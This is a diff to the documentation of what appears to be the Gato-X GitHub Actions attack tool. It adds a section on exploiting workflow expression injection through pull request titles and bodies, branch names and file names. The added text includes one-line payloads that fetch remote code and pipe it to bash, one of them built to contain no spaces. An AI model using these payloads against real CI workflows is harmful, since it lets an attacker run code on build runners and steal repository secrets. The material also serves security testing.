@@ -34,7 +34,27 @@ There are many other tools that run arbitrary code from a file under the hood - 
 
 ### Injection
 
-If you have injection via GitHub context expression, then your payload will depend on what is under your control and what language you are injecting into.
+If you have injection via GitHub context expression, then your payload will depend on what is under your control and what language you are injecting into and what your injection point is.
+
+#### Title or Body Injection 
+
+This is the most likely scenario. If you have full control of the payload (such as from an issue or pull request body), then it should be a trivial to create a payload. The most straightforward way is a `curl YOUR_PAYLOAD_URL | bash` form. I tend to use a gist, but you can use anything.
+
+If you are injecting into bash, then it is trivial to deploy your payload. Just be mindful of quotes, because if the injection point is something like: `echo '${{ github.event.pull_request.title }}', then you will need to escape or close the quotes for your payload to run.
+
+If your injection point is within a `github-script` block, then you'll need to make sure to that the resulting script block has correct syntax after injection, otherwise it might crash instead of running anything.
+
+#### Branch Name Injection
+
+If you have control over the branch name that is referenced by context, then it is also easy to run arbitrary code. The primary limitation is that you cannot use spaces. I typically use something like:
+
+`{curl,-sSFL,MY_PAYLOAD_URL}${IFS}|${IFS}bash`
+
+#### File Name Injection
+
+I've seen this a few times. It was more common back when `tj-actions/changed-files` did not sanitize output by default, but you might still see workflows that use old versions of it.
+
+The payload is similar to the branch name payload, but you cannot have `/` characters, so you need to serve your payload from a domain you control. I typically set a redirect rule to my gist and continue as usual.
 
 ## Actions Post Exploitation
 
@@ -96,7 +116,6 @@ options:
 
 To search through sourcegraph, use the `--sourcegraph` flag combined with the `-q` parameter. If the flag is excluded, then
 it will use the default self-hosted runner search query coded into Gato-X.
-
 
 
 ## GitHub Code Search
